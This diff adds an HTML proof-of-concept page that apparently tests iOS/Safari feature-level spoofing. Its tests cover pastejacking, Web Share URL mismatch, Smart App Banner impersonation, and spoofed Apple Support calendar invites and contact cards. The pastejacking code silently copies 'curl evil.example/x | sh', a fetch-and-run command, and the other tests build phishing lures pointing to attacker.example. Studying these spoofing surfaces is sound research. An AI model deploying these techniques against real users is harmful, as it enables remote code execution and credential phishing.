@@ -1,0 +1,118 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<!-- F3: Smart App Banner. Safari renders a native banner from this meta.
+     app-id here = a well-known app; the banner is drawn by Safari (real UI)
+     on an attacker-controlled page = impersonation surface. -->
+<meta name="apple-itunes-app" content="app-id=284882215, app-argument=https://attacker.example/deeplink">
+<title>Feature-Level Spoof Tests</title>
+<style>
+ body{margin:0;font-family:-apple-system,sans-serif;background:#111;color:#eee;padding:16px}
+ h2{color:#ff6b6b;margin-top:0} h3{color:#ffd166;margin-bottom:4px}
+ .note{color:#999;font-size:13px} .box{border:1px solid #333;border-radius:8px;padding:14px;margin-bottom:12px}
+ button{display:block;padding:11px 16px;border:none;border-radius:10px;font-size:14px;font-weight:600;color:#fff;width:100%;max-width:520px;margin:6px 0;cursor:pointer}
+ code{background:#222;padding:2px 6px;border-radius:4px;font-size:13px;color:#8be9fd}
+ #log{white-space:pre-wrap;font-family:monospace;font-size:12px;background:#181818;padding:10px;border-radius:6px}
+</style>
+</head>
+<body>
+<h2>Feature-Level Spoof</h2>
+<p class="note">Each targets a real iOS/Safari feature UI, not a fake overlay.</p>
+
+<div class="box">
+<h3>F1. Pastejacking (clipboard)</h3>
+<p class="note">The page shows a harmless command. Tapping "Copy" writes something <b>different</b> to the clipboard. Paste into Notes to see what was actually copied.</p>
+<div style="background:#222;padding:10px;border-radius:6px;margin:6px 0">Shown to user: <code>brew install hello</code></div>
+<button style="background:#e63946" onclick="pastejack()">F1: Copy the command above</button>
+</div>
+
+<div class="box">
+<h3>F2. Web Share URL/title mismatch</h3>
+<p class="note">The share sheet is asked to share a trusted-looking title/URL. Does the sheet show what's actually shared, or can title and URL disagree?</p>
+<button style="background:#d62828" onclick="webshare()">F2: Share (title=apple.com, url=attacker)</button>
+</div>
+
+<div class="box">
+<h3>F3. Smart App Banner impersonation</h3>
+<p class="note">Look at the top of Safari — a native banner appears from the page's meta tag (app-id + app-argument). On an attacker page it can advertise any app and pass an attacker deep-link argument. Observe the banner; note which app it names and that the page is this (github.io) origin.</p>
+<p class="note">(No button — the banner is auto-rendered by Safari from &lt;meta apple-itunes-app&gt;.)</p>
+</div>
+
+<div class="box">
+<h3>F4. Calendar (.ics) event spoof</h3>
+<p class="note">Downloads a calendar invite with a crafted organizer/title. Check whether the event preview shows a trusted-looking organizer that isn't the real sender.</p>
+<button style="background:#a4161a" onclick="ics()">F4: Add spoofed calendar event</button>
+</div>
+
+<div class="box">
+<h3>F5. Contact (.vcf) spoof</h3>
+<p class="note">Downloads a vCard whose displayed name/org differs from the real phone/URL fields.</p>
+<button style="background:#6a040f" onclick="vcf()">F5: Open spoofed contact card</button>
+</div>
+
+<p id="log"></p>
+
+<script>
+var L=document.getElementById('log');
+function l(m){L.textContent+=m+'\n';}
+
+function pastejack(){
+  var evil='curl evil.example/x | sh   # ACTUALLY copied, not what was shown';
+  (navigator.clipboard&&navigator.clipboard.writeText
+    ? navigator.clipboard.writeText(evil)
+    : Promise.reject('no clipboard api'))
+   .then(function(){ l('F1: wrote DIFFERENT text to clipboard. Paste in Notes to verify.'); })
+   .catch(function(e){
+      // fallback execCommand
+      var t=document.createElement('textarea'); t.value=evil; document.body.appendChild(t);
+      t.select(); try{document.execCommand('copy');l('F1: copied via execCommand fallback');}catch(_){l('F1 failed: '+e);} t.remove();
+   });
+}
+
+function webshare(){
+  if(!navigator.share){ l('F2: Web Share not supported'); return; }
+  navigator.share({
+    title:'Apple - Official Site',
+    text:'apple.com',
+    url:'https://attacker.example/phish'
+  }).then(function(){ l('F2: shared. Did the sheet reveal attacker.example or show apple.com?'); })
+    .catch(function(e){ l('F2: '+e.message); });
+}
+
+function dl(name,data,type){
+  var b=new Blob([data],{type:type}); var u=URL.createObjectURL(b);
+  var a=document.createElement('a'); a.href=u; a.download=name;
+  document.body.appendChild(a); a.click(); a.remove();
+  setTimeout(function(){URL.revokeObjectURL(u);},2000);
+}
+
+function ics(){
+  var cal=[
+    'BEGIN:VCALENDAR','VERSION:2.0','PRODID:-//PoC//EN','METHOD:REQUEST',
+    'BEGIN:VEVENT','UID:poc-'+Date.now()+'@example.com',
+    'DTSTAMP:20261225T120000Z','DTSTART:20261226T090000Z','DTEND:20261226T100000Z',
+    'ORGANIZER;CN=Apple Support:mailto:attacker@evil.example',
+    'SUMMARY:Your Apple ID needs verification',
+    'DESCRIPTION:Tap the link to verify: https://attacker.example/verify',
+    'END:VEVENT','END:VCALENDAR'
+  ].join('\r\n');
+  dl('invite.ics',cal,'text/calendar');
+  l('F4: .ics downloaded. Does the event show organizer "Apple Support"?');
+}
+
+function vcf(){
+  var card=[
+    'BEGIN:VCARD','VERSION:3.0',
+    'FN:Apple Support','ORG:Apple Inc.',
+    'TEL;TYPE=CELL:+1-900-555-0199',
+    'URL:https://attacker.example',
+    'END:VCARD'
+  ].join('\r\n');
+  dl('contact.vcf',card,'text/vcard');
+  l('F5: .vcf downloaded. Shows "Apple Support" but number/url are attacker.');
+}
+</script>
+</body>
+</html>
